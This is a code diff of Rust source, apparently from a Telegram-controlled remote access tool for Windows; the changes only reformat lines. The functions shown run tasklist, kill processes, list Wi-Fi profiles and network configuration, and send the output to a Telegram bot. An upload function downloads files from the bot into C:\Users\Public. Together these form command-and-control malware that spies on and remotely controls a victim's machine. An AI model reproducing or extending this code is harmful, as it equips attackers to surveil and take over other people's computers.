@@ -6,9 +6,7 @@ use crate::telegram::{send_message, send_file, escape_html};
 use crate::config;
 
 pub fn ps(client: &Client) {
-    let out = Command::new("cmd.exe")
-        .args(["/C", "tasklist /FO TABLE /NH"])
-        .output();
+    let out = Command::new("cmd.exe").args(["/C", "tasklist /FO TABLE /NH"]).output();
     match out {
         Ok(o) => {
             let stdout = String::from_utf8_lossy(&o.stdout);
@@ -28,9 +26,7 @@ pub fn killpid(client: &Client, args: &str) {
         Ok(o) => {
             let stdout = String::from_utf8_lossy(&o.stdout);
             let stderr = String::from_utf8_lossy(&o.stderr);
-            let msg = format!("<b>Kill PID {}</b>\n<pre>{}{}</pre>",
-                escape_html(args), escape_html(&stdout), escape_html(&stderr));
-            send_message(client, &msg);
+            send_message(client, &format!("<b>Kill PID {}</b>\n<pre>{}{}</pre>", escape_html(args), escape_html(&stdout), escape_html(&stderr)));
         }
         Err(e) => send_message(client, &format!("<b>Error:</b> <pre>{}</pre>", escape_html(&e.to_string()))),
     }
@@ -67,9 +63,7 @@ pub fn download(client: &Client, args: &str) {
 }
 
 pub fn wifi(client: &Client) {
-    let out = Command::new("cmd.exe")
-        .args(["/C", "netsh wlan show profiles"])
-        .output();
+    let out = Command::new("cmd.exe").args(["/C", "netsh wlan show profiles"]).output();
     match out {
         Ok(o) => {
             let s = String::from_utf8_lossy(&o.stdout);
@@ -81,9 +75,7 @@ pub fn wifi(client: &Client) {
 }
 
 pub fn ipinfo(client: &Client) {
-    let out = Command::new("cmd.exe")
-        .args(["/C", "ipconfig /all"])
-        .output();
+    let out = Command::new("cmd.exe").args(["/C", "ipconfig /all"]).output();
     match out {
         Ok(o) => {
             let s = String::from_utf8_lossy(&o.stdout);
@@ -95,8 +87,7 @@ pub fn ipinfo(client: &Client) {
 }
 
 pub fn upload(client: &Client, file_id: &str, file_name: &str) {
-    let url = format!("https://api.telegram.org/bot{}/getFile?file_id={}",
-        config::bot_token(), file_id);
+    let url = format!("https://api.telegram.org/bot{}/getFile?file_id={}", config::bot_token(), file_id);
     let resp = client.get(&url).send();
     let file_path = match resp {
         Ok(r) => {
@@ -105,20 +96,15 @@ pub fn upload(client: &Client, file_id: &str, file_name: &str) {
         }
         Err(_) => return,
     };
-    if file_path.is_empty() {
-        return send_message(client, "<b>Error</b>\n<pre>getFile failed</pre>");
-    }
-    let dl_url = format!("https://api.telegram.org/file/bot{}/{}",
-        config::bot_token(), file_path);
+    if file_path.is_empty() { return send_message(client, "<b>Error</b>\n<pre>getFile failed</pre>"); }
+    let dl_url = format!("https://api.telegram.org/file/bot{}/{}", config::bot_token(), file_path);
     let target = format!("C:\\Users\\Public\\{}", file_name);
     let resp = client.get(&dl_url).send();
     match resp {
         Ok(r) => {
             if let Ok(bytes) = r.bytes() {
                 if fs::write(&target, &bytes).is_ok() {
-                    return send_message(client, &format!(
-                        "<b>Upload</b>\n<pre>saved to {}</pre>", escape_html(&target)
-                    ));
+                    return send_message(client, &format!("<b>Upload</b>\n<pre>saved to {}</pre>", escape_html(&target)));
                 }
             }
             send_message(client, "<b>Error</b>\n<pre>write failed</pre>");
